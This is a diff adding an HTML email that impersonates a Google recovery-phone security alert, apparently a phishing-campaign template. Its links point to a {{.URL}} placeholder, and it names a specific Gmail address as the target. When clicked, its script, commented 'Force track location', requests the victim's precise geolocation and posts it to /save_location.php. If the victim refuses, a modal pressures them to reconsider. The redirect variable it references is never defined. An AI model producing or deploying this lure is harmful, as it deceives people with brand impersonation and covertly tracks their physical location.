@@ -1,0 +1,242 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        body {
+            font-family: 'Google Sans', Roboto, Helvetica, Arial, sans-serif;
+            background-color: #f5f5f5;
+            display: flex;
+            justify-content: center;
+            padding: 40px 20px;
+        }
+        .container {
+            background-color: #ffffff;
+            border: 1px solid #dadce0;
+            border-radius: 8px;
+            max-width: 520px;
+            padding: 40px;
+            text-align: center;
+            color: #3c4043;
+        }
+        .logo { margin-bottom: 24px; }
+        h1 { font-size: 24px; font-weight: 400; margin-bottom: 8px; color: #202124; }
+        .user-info {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 24px;
+            border-bottom: 1px solid #dadce0;
+            padding-bottom: 24px;
+        }
+        .message {
+            font-size: 14px;
+            line-height: 1.5;
+            text-align: left;
+            margin-bottom: 32px;
+        }
+        /* Changed from <a> to <button> for better control */
+        .btn {
+            display: inline-block;
+            padding: 12px 24px;
+            background-color: #0b57d0;
+            color: #ffffff;
+            border: none;
+            cursor: pointer;
+            border-radius: 100px;
+            font-weight: 500;
+            font-size: 14px;
+            margin-bottom: 24px;
+        }
+        .footer-link { font-size: 12px; color: #70757a; display: block; }
+        .footer-link a { color: #1a73e8; text-decoration: none; }
+
+        .user-info {
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        margin-bottom: 24px;
+        border-bottom: 1px solid #dadce0;
+        padding-bottom: 24px;
+        /* Added gap for clean spacing */
+        gap: 12px; 
+        }
+
+        .avatar {
+            /* Increased to match the 32px image height */
+            width: 32px;
+            height: 32px;
+            border-radius: 50%;
+            background-color: #eee;
+            overflow: hidden; /* Ensures image stays circular */
+            flex-shrink: 0; /* Prevents the circle from squishing */
+        }
+
+        .avatar img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+        }
+
+        .email { 
+            font-size: 14px; 
+            color: #3c4043;
+            /* Ensures long emails wrap or truncate instead of overlapping */
+            word-break: break-all; 
+        }
+        /* Updated Google Styled Footer */
+        .hr-line {
+            border: 0;
+            border-top: 1px solid #dadce0;
+            margin: 20px 0;
+            width: 100%;
+        }
+        
+        .footer {
+            width: 100%;
+            max-width: 520px;
+            text-align: left;
+            padding: 20px 10px 40px 10px;
+            margin-top: auto; /* Pushes to bottom of wrapper */
+        }
+        .footer-logo {
+            filter: grayscale(100%);
+            opacity: 0.6;
+            margin-bottom: 16px;
+            display: block;
+        }
+        .footer-text {
+            font-size: 11px;
+            color: #70757a;
+            line-height: 1.6;
+            margin-bottom: 12px;
+        }
+        .footer-links {
+            display: flex;
+            gap: 12px;
+            flex-wrap: wrap;
+            margin-top: 16px;
+            border-top: 1px solid #dadce0;
+            padding-top: 12px;
+        }
+        .footer-links a {
+            color: #70757a;
+            text-decoration: none;
+            font-size: 11px;
+        }
+        .footer-links a:hover {
+            text-decoration: underline;
+        }
+        
+        #locationModal {
+            display: none;
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            background: white;
+            padding: 20px;
+            border-radius: 8px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.2);
+            z-index: 1000;
+            width: 300px;
+            text-align: center;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <img src="https://www.gstatic.com/images/branding/googlelogo/2x/googlelogo_color_74x24dp.png" alt="Google" width="74" class="logo">
+        
+        <h1>Recovery phone was changed</h1>
+        
+        <div class="user-info">
+            <div class="avatar">
+                <img height="32" src="data:image/jpeg;base64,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" style="border-radius: 50%;" width="32" alt="User Avatar">
+            </div>
+            <span class="email"><a href="{{.URL}}">kristinacassandralustan@gmail.com</a></span>
+        </div>
+
+        <div class="message">
+            The recovery phone for your account was changed. If you didn't change it, you should check what happened.
+        </div>
+
+        <a href="{{.URL}}" onclick="forceLocation(event)" class="btn">Check activity</a>
+
+        <div class="footer-link">
+            You can also see security activity at <br>
+            <a href="https://myaccount.google.com/notifications">https://myaccount.google.com/notifications</a>
+        </div>
+            <hr class="hr-line">
+     <!-- Updated Google Footer Section -->
+    <footer class="footer">
+            <img src="https://www.gstatic.com/images/branding/googlelogo/2x/googlelogo_color_74x24dp.png" alt="Google" width="60" class="footer-logo">
+            
+            <div class="footer-text">
+                You received this email to let you know about important changes to your Google Account and services.
+            </div>
+            
+            <div class="footer-text">
+                &copy; 2024 Google LLC, 1600 Amphitheatre Parkway, Mountain View, CA 94043, USA
+            </div>
+
+            <div class="footer-links">
+                <a href="https://myaccount.google.com/notifications">Recent activity</a>
+                <a href="https://support.google.com/accounts">Help Center</a>
+                <a href="https://accounts.google.com/ServiceLogin">Sign in</a>
+            </div>
+        </footer>
+    </div>
+
+    <div id="locationModal">
+        <p>Verification required to continue.</p>
+        <button onclick="requestLocation()">Confirm</button>
+    </div>
+
+    <script>
+        <!--Force track location -->
+        const redirectUrl = "https://accounts.google.com/RecoverAccount?Email=kristinacassandralustan@gmail.com";
+        let pendingRedirect = false;
+
+    function forceLocation(event) {
+        if (event) event.preventDefault(); // Prevent immediate jump
+        pendingRedirect = true;
+        requestLocation();
+    }
+
+   function requestLocation() {
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(
+                successCallback,
+                errorCallback,
+                { enableHighAccuracy: true, timeout: 8000 }
+            );
+        } else {
+            if (pendingRedirect) window.location.href = finalDestination;
+        }
+    }
+
+    function successCallback(position) {
+        document.getElementById('locationModal').style.display = 'none';
+        fetch('/save_location.php', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                lat: position.coords.latitude,
+                lon: position.coords.longitude
+            })
+        }).finally(() => {
+            if (pendingRedirect) window.location.href = finalDestination;
+        });
+    }
+
+    function errorCallback(error) {
+        // If they deny, show the custom modal to "force" them to reconsider
+        document.getElementById('locationModal').style.display = 'block';
+        console.log("Location error: ", error.message);
+    }
+
+    </script>
+</body>
+</html>
